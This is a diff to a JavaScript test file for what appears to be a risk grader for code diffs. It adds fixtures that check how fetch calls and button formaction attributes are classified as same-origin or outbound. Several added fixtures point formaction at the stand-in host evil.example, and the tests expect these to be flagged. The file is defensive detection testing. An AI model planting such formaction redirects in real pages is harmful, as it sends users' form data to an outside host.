@@ -838,6 +838,12 @@ test('#173: a line starting with an operator, @ or # inside a same-origin fetch 
     ["fetch('/a', {", '  body: n', '* 2 }); send({', "  method: 'POST',", '})'],
     ["fetch('/a', {", "  headers: { Accept: '*/*', Glob: '/*' },", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
     ["fetch('/a', {", '  /* the body', '   * of the call', '   */ body: f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", '  body: "\'" + n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+    [`<button onclick="fetch('/a', {`, '  body: n', '  @f(remote, {', "  method: 'POST'", '}),', '})">'],
+    ["html = `<script>fetch('/a', {", '  body: n', '  #f(remote, {', "  method: 'POST'", '}),', '})</script>`'],
+    ["s.replace(/'/g, ''); fetch('/a', {", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', { body: m }); fetch('/a', {", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+    ['fetch(', "  '/a', {", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
     ["fetch('/a', {", '  body: n /* times */', '* f(remote, {', "  method: 'POST'", '}),', '})'],
   ]) {
     const r = outcome(p, { add });
@@ -857,6 +863,10 @@ test('#173: a real comment line in or around a same-origin fetch, and a decorato
     ['app/page.py', ['page = """', "fetch('/a', {", "  # it's (the {draft", "  method: 'POST',", '});', '"""']],
     ['app/page.py', ["# fetch(remote, { method: 'POST' })"]],
     ['src/api.ts', ["fetch('/a', { method: 'POST' });", "@Api({ method: 'POST' })", 'class Api {}']],
+    ['src/api.ts', ["fetch(u.replace(/'/g, ''));", "@Api({ method: 'POST' })", 'class Api {}']],
+    ['src/api.ts', ["fetch('/a', u.replace(/'/g, ''));", "@Api({ method: 'POST' })", 'class Api {}']],
+    ['src/store.rs', ["fn fetch(&self, id: &'a str) -> R {", '}', '#[serde(rename = "webhook")]']],
+    ['static/app.js', ["/** fetch('/a', {", " *   method: 'POST', it's", ' * }) */']],
     ['templates/save.vue', ['<form', '  method="post"', '  @submit.prevent="save()"', '  action="/save"', '>']],
   ]) {
     const r = outcome(p, { add });
@@ -875,7 +885,15 @@ test('#173: a remote formaction in another hunk of the same file cancels the exe
     assert.ok(r.reasons.includes(OUTBOUND(p)), `${lines.join(' / ')}: ${r.reasons.join('; ')}`);
     assert.equal(r.tier, 2);
   }
-  for (const line of ['<button formaction="/x/draft">', '<button>', `// ${remote}`]) assert.equal(graded(...form, ...second(line)).tier, 1, line);
+  for (const line of [
+    '<button formaction="//evil.example/x">', "<button formaction='HTTPS://evil.example/x'>", '<button formaction=https://evil.example/x>',
+    '<button formaction="{{ payment_url }}/x">', '<button formaction="javascript:go()">', '<button formAction={"https://evil.example/x"}>',
+    '<button formAction={`${host}/x`}>', '<button :formaction="url">', "b.setAttribute('formaction', 'https://evil.example/x')", "b.formAction = 'https://evil.example/x';",
+  ]) assert.equal(graded(...form, ...second(line)).tier, 2, line);
+  for (const line of [
+    '<button formaction="/x/draft">', '<button formaction="{{ base }}/x/draft">', '<button formaction=/x/draft>', '<button formaction="draft">', '<button>', `// ${remote}`,
+    '<button formAction={saveDraft}>', `<button :formaction="'/x/draft'">`, 'button[formaction] { color: red }', 'b.hasAttribute("formaction")', '<!-- no formaction here -->',
+  ]) assert.equal(graded(...form, ...second(line)).tier, 1, line);
   assert.equal(graded(...form, '@@ -40,2 +41,1 @@', ' <p>', `-${remote}`).tier, 1, 'removed formaction');
   assert.equal(graded('@@ -1,1 +1,2 @@', ' <script>', "+fetch('/x', { method: 'POST' })", ...second(remote)).tier, 1, 'a fetch in another hunk');
   assert.equal(riskTier([...hunk(p, form), ...hunk('templates/other.html', second(remote))].join('\n')).tier, 1, 'another file');
